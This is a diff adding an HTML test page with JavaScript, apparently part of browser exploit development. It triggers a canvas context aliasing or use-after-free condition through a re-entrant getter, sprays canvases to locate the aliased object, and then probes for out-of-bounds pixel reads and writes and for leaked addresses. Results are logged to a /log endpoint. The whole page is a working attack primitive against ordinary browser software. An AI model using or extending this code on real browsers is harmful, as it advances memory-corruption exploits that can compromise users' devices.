@@ -1,0 +1,336 @@
+<!DOCTYPE html>
+<html>
+<head><meta charset="utf-8"><title>S20B</title></head>
+<body style="background:#111;color:#0f0;font-family:monospace;padding:10px">
+<button id="b" onclick="go()" style="font-size:28px;padding:15px 40px;background:#f00;color:#fff;border:none">START</button>
+<div id="s" style="font-size:12px;margin-top:10px;white-space:pre;max-height:90vh;overflow-y:auto"></div>
+<script>
+function L(s){try{var x=new XMLHttpRequest();x.open("POST","/log",false);x.setRequestHeader("Content-Type","application/json");x.send('{"msg":"'+s.replace(/[\\"]/g,function(c){return '\\'+c;})+'"}');}catch(e){}}
+function S(s){var d=document.getElementById("s");d.textContent+=s+"\n";d.scrollTop=d.scrollHeight;}
+function hexbyte(b){return ("0"+b.toString(16)).slice(-2);}
+
+// Setup UAF + alias
+function setup(){
+  var canvas=document.createElement("canvas");
+  canvas.width=32;canvas.height=32;
+  var dCtx=null;
+  var opts={};
+  Object.defineProperty(opts,"alpha",{get:function(){dCtx=canvas.getContext("2d");return true;}});
+  try{canvas.getContext("bitmaprenderer",opts);}catch(e){}
+  if(!dCtx) return null;
+
+  var sprayCtxs=[];
+  var sprayCanvases=[];
+  for(var i=0;i<10;i++){
+    var c=document.createElement("canvas");c.width=32;c.height=32;
+    var ctx=c.getContext("2d");
+    ctx.lineWidth=4400+i;
+    sprayCtxs.push(ctx);
+    sprayCanvases.push(c);
+  }
+  var lw=dCtx.lineWidth;
+  if(lw<4400||lw>=4410) return null;
+  var idx=lw-4400;
+  return {dCtx:dCtx, vCtx:sprayCtxs[idx], vCanvas:sprayCanvases[idx], origCanvas:canvas, idx:idx};
+}
+
+function go(){
+document.getElementById("b").style.display="none";
+L("=== S20B: Canvas Alias Deep Probe ===");
+S("running...");
+
+var uaf=setup();
+if(!uaf){L("FAIL: no alias");S("FAIL");return;}
+L("alias OK idx="+uaf.idx);
+
+// === T1: Enumerate ALL properties of dCtx ===
+L("--- T1: All dCtx properties ---");
+try{
+  var props=[];
+  for(var k in uaf.dCtx) props.push(k);
+  L("T1: enumerable props ("+props.length+"): "+props.join(","));
+
+  // Also check for non-standard WebKit properties
+  var nonStd=["webkitLineDash","webkitLineDashOffset","webkitImageSmoothingEnabled",
+    "webkitBackingStorePixelRatio","backingStorePixelRatio",
+    "webkitGetImageDataHD","webkitPutImageDataHD",
+    "currentTransform","mozCurrentTransform","mozCurrentTransformInverse",
+    "getContextAttributes","drawFocusIfNeeded","scrollPathIntoView",
+    "isPointInPath","isPointInStroke","createConicGradient",
+    "roundRect","reset","isContextLost","getTransform","setTransform",
+    "createImageData","getImageData","putImageData","toDataURL","toBlob"];
+  for(var i=0;i<nonStd.length;i++){
+    var val=uaf.dCtx[nonStd[i]];
+    if(val!==undefined) L("T1: ."+nonStd[i]+"="+typeof val);
+  }
+}catch(e){L("T1: "+e.message);}
+
+// === T2: toDataURL through original canvas (has bitmaprenderer) ===
+L("--- T2: toDataURL on origCanvas ---");
+try{
+  var url1=uaf.origCanvas.toDataURL("image/png");
+  L("T2: origCanvas dataURL len="+url1.length);
+  L("T2: prefix="+url1.substring(0,40));
+}catch(e){L("T2: origCanvas err: "+e.message);}
+
+// === T3: toDataURL on spray canvas ===
+L("--- T3: toDataURL on sprayCanvas ---");
+try{
+  uaf.vCtx.fillStyle="#ff0000";
+  uaf.vCtx.fillRect(0,0,32,32);
+  var url2=uaf.vCanvas.toDataURL("image/png");
+  L("T3: vCanvas dataURL len="+url2.length);
+}catch(e){L("T3: vCanvas err: "+e.message);}
+
+// === T4: createImageBitmap from aliased canvas ===
+L("--- T4: createImageBitmap ---");
+try{
+  createImageBitmap(uaf.vCanvas).then(function(bmp){
+    L("T4: bitmap "+bmp.width+"x"+bmp.height);
+
+    // Transfer bitmap to a new canvas and read pixels
+    var tc=document.createElement("canvas");tc.width=32;tc.height=32;
+    var tctx=tc.getContext("2d");
+    tctx.drawImage(bmp,0,0);
+    var id=tctx.getImageData(0,0,4,1);
+    L("T4: pixel[0,0]=rgba("+id.data[0]+","+id.data[1]+","+id.data[2]+","+id.data[3]+")");
+    bmp.close();
+  }).catch(function(e){L("T4: err: "+e.message);});
+}catch(e){L("T4: "+e.message);}
+
+// === T5: measureText through alias ===
+L("--- T5: measureText ---");
+try{
+  uaf.dCtx.font="16px sans-serif";
+  var tm=uaf.dCtx.measureText("ABCDEFGHIJ");
+  L("T5: width="+tm.width);
+  // Check for extended TextMetrics properties
+  var tmProps=["actualBoundingBoxLeft","actualBoundingBoxRight",
+    "actualBoundingBoxAscent","actualBoundingBoxDescent",
+    "fontBoundingBoxAscent","fontBoundingBoxDescent",
+    "emHeightAscent","emHeightDescent",
+    "hangingBaseline","alphabeticBaseline","ideographicBaseline"];
+  for(var i=0;i<tmProps.length;i++){
+    var v=tm[tmProps[i]];
+    if(v!==undefined) L("T5: ."+tmProps[i]+"="+v);
+  }
+}catch(e){L("T5: "+e.message);}
+
+// === T6: isPointInPath / isPointInStroke ===
+L("--- T6: isPointInPath ---");
+try{
+  uaf.dCtx.beginPath();
+  uaf.dCtx.rect(5,5,20,20);
+  var inPath=uaf.dCtx.isPointInPath(10,10);
+  var inStroke=uaf.dCtx.isPointInStroke(5,5);
+  L("T6: isPointInPath(10,10)="+inPath);
+  L("T6: isPointInStroke(5,5)="+inStroke);
+}catch(e){L("T6: "+e.message);}
+
+// === T7: Resize spray canvas while dCtx holds alias ===
+L("--- T7: Resize spray canvas ---");
+try{
+  // Before resize
+  var lw1=uaf.dCtx.lineWidth;
+  L("T7: before resize lw="+lw1);
+
+  // Resize spray canvas — this RESETS the 2d context state
+  uaf.vCanvas.width=16;
+  uaf.vCanvas.height=16;
+
+  // After resize — does dCtx still work?
+  var lw2=uaf.dCtx.lineWidth;
+  L("T7: after resize to 16x16, dCtx.lw="+lw2);
+
+  // Try to read pixels from resized canvas through dCtx
+  try{
+    var id=uaf.dCtx.getImageData(0,0,16,16);
+    L("T7: getImageData OK: "+id.width+"x"+id.height+" len="+id.data.length);
+    var nonzero=0;
+    for(var j=0;j<id.data.length;j++) if(id.data[j]!==0) nonzero++;
+    L("T7: nonzero pixels="+nonzero);
+  }catch(e){L("T7: getImageData err: "+e.message);}
+
+  // Resize to VERY small
+  uaf.vCanvas.width=1;
+  uaf.vCanvas.height=1;
+  var lw3=uaf.dCtx.lineWidth;
+  L("T7: after resize to 1x1, dCtx.lw="+lw3);
+
+  // Now resize BACK to 32x32 — does new backing buffer differ?
+  uaf.vCanvas.width=32;
+  uaf.vCanvas.height=32;
+  var lw4=uaf.dCtx.lineWidth;
+  L("T7: after resize back to 32x32, dCtx.lw="+lw4);
+
+  // getImageData with LARGER rect than canvas
+  try{
+    var id2=uaf.dCtx.getImageData(0,0,64,64);
+    L("T7: getImageData(64x64) = "+id2.width+"x"+id2.height+" len="+id2.data.length);
+    var nz=0;
+    for(var j=0;j<Math.min(id2.data.length,256);j++) if(id2.data[j]!==0) nz++;
+    L("T7: first 256 bytes nonzero="+nz);
+  }catch(e){L("T7: getImageData(64x64) err: "+e.message);}
+}catch(e){L("T7: resize err: "+e.message);}
+
+// === T8: putImageData with offset/dirty rect ===
+L("--- T8: putImageData edge cases ---");
+try{
+  // Reset canvas
+  uaf.vCanvas.width=32;uaf.vCanvas.height=32;
+  uaf.vCtx.fillStyle="#000000";
+  uaf.vCtx.fillRect(0,0,32,32);
+
+  // Create imagedata with known pattern
+  var id=uaf.dCtx.createImageData(32,32);
+  for(var j=0;j<id.data.length;j++) id.data[j]=0xAA;
+
+  // Put with negative offset — might clip or crash
+  try{
+    uaf.dCtx.putImageData(id,-16,-16);
+    L("T8: putImageData(-16,-16) OK");
+  }catch(e){L("T8: putImageData(-16,-16) err: "+e.message);}
+
+  // Put with offset beyond canvas
+  try{
+    uaf.dCtx.putImageData(id,100,100);
+    L("T8: putImageData(100,100) OK");
+  }catch(e){L("T8: putImageData(100,100) err: "+e.message);}
+
+  // Put with dirty rect
+  try{
+    uaf.dCtx.putImageData(id,0,0, -10,-10,100,100);
+    L("T8: putImageData with dirty(-10,-10,100,100) OK");
+  }catch(e){L("T8: dirty err: "+e.message);}
+
+  // Read back — did the negative offsets cause OOB write?
+  var id2=uaf.dCtx.getImageData(0,0,32,32);
+  var pat=0;
+  for(var j=0;j<id2.data.length;j++) if(id2.data[j]===0xAA) pat++;
+  L("T8: 0xAA pixels in readback="+pat+"/"+id2.data.length);
+}catch(e){L("T8: "+e.message);}
+
+// === T9: drawImage with extreme transform ===
+L("--- T9: drawImage + extreme transform ---");
+try{
+  // Set transform to very large scale
+  uaf.dCtx.setTransform(1e15,0,0,1e15,0,0);
+  // Draw 1x1 red pixel — with 1e15 scale, should fill a huge area
+  // but canvas is only 32x32, so it clips
+  uaf.dCtx.fillStyle="#ff0000";
+  uaf.dCtx.fillRect(0,0,1,1);
+  L("T9: fillRect with 1e15 scale OK");
+
+  // Read pixels
+  uaf.dCtx.setTransform(1,0,0,1,0,0);
+  var id=uaf.dCtx.getImageData(0,0,32,32);
+  var red=0;
+  for(var j=0;j<id.data.length;j+=4) if(id.data[j]===255&&id.data[j+1]===0) red++;
+  L("T9: red pixels="+red+"/"+id.data.length/4);
+}catch(e){L("T9: "+e.message);}
+
+// === T10: Check captureStream ===
+L("--- T10: captureStream ---");
+try{
+  if(typeof uaf.vCanvas.captureStream==="function"){
+    var stream=uaf.vCanvas.captureStream(0);
+    L("T10: *** captureStream AVAILABLE! tracks="+stream.getTracks().length+" ***");
+    var track=stream.getTracks()[0];
+    if(track) L("T10: track kind="+track.kind+" label="+track.label);
+  }else{
+    L("T10: captureStream not available");
+  }
+}catch(e){L("T10: "+e.message);}
+
+// === T11: Check WebKit-specific extensions ===
+L("--- T11: WebKit extensions ---");
+try{
+  var checks={
+    "webkitGetImageDataHD":typeof uaf.dCtx.webkitGetImageDataHD,
+    "webkitPutImageDataHD":typeof uaf.dCtx.webkitPutImageDataHD,
+    "getContextAttributes":typeof uaf.dCtx.getContextAttributes,
+    "drawFocusIfNeeded":typeof uaf.dCtx.drawFocusIfNeeded,
+    "createConicGradient":typeof uaf.dCtx.createConicGradient,
+    "roundRect":typeof uaf.dCtx.roundRect,
+    "reset":typeof uaf.dCtx.reset,
+    "isContextLost":typeof uaf.dCtx.isContextLost,
+    "filter":typeof uaf.dCtx.filter,
+    "letterSpacing":typeof uaf.dCtx.letterSpacing,
+    "wordSpacing":typeof uaf.dCtx.wordSpacing,
+    "fontKerning":typeof uaf.dCtx.fontKerning,
+    "fontStretch":typeof uaf.dCtx.fontStretch,
+    "fontVariantCaps":typeof uaf.dCtx.fontVariantCaps,
+    "textRendering":typeof uaf.dCtx.textRendering
+  };
+  for(var k in checks){
+    if(checks[k]!=="undefined") L("T11: ."+k+"="+checks[k]);
+  }
+
+  // Try getContextAttributes
+  if(typeof uaf.dCtx.getContextAttributes==="function"){
+    var attrs=uaf.dCtx.getContextAttributes();
+    L("T11: contextAttributes="+JSON.stringify(attrs));
+  }
+}catch(e){L("T11: "+e.message);}
+
+// === T12: Original canvas bitmaprenderer operations ===
+L("--- T12: bitmaprenderer on origCanvas ---");
+try{
+  var brCtx=uaf.origCanvas.getContext("bitmaprenderer");
+  L("T12: brCtx="+!!brCtx);
+  if(brCtx){
+    L("T12: brCtx type="+brCtx.constructor.name);
+    // Try transferFromImageBitmap(null) — clears canvas
+    try{
+      brCtx.transferFromImageBitmap(null);
+      L("T12: transfer(null) OK");
+    }catch(e){L("T12: transfer(null) err: "+e.message);}
+
+    // Create bitmap and transfer
+    try{
+      createImageBitmap(uaf.vCanvas).then(function(bmp){
+        brCtx.transferFromImageBitmap(bmp);
+        L("T12: transfer(bitmap) OK");
+
+        // Now read origCanvas — does it have pixels?
+        // origCanvas has bitmaprenderer, can we getImageData?
+        // No — origCanvas doesn't have 2D context
+        // But we can draw it to another canvas
+        var tc=document.createElement("canvas");tc.width=32;tc.height=32;
+        var tctx=tc.getContext("2d");
+        tctx.drawImage(uaf.origCanvas,0,0);
+        var id=tctx.getImageData(0,0,4,1);
+        L("T12: origCanvas pixel[0,0]=rgba("+id.data[0]+","+id.data[1]+","+id.data[2]+","+id.data[3]+")");
+      }).catch(function(e){L("T12: bitmap err: "+e.message);});
+    }catch(e){L("T12: "+e.message);}
+  }
+}catch(e){L("T12: "+e.message);}
+
+// === T13: Check Error.stack for addresses ===
+L("--- T13: Error.stack ---");
+try{
+  var e=new Error("test");
+  L("T13: stack="+e.stack.substring(0,200));
+}catch(e){L("T13: "+e.message);}
+
+// === T14: toString on internal objects ===
+L("--- T14: toString ---");
+try{
+  L("T14: dCtx.toString()="+uaf.dCtx.toString());
+  L("T14: canvas.toString()="+uaf.vCanvas.toString());
+  var grad=uaf.dCtx.createLinearGradient(0,0,100,100);
+  L("T14: gradient.toString()="+grad.toString());
+  var pat=uaf.dCtx.createPattern(uaf.vCanvas,"repeat");
+  L("T14: pattern.toString()="+pat.toString());
+  var p=new Path2D();
+  L("T14: path2d.toString()="+p.toString());
+}catch(e){L("T14: "+e.message);}
+
+setTimeout(function(){
+  S("DONE");
+  L("=== S20B DONE ===");
+},2000);
+}
+</script>
+</body>
+</html>
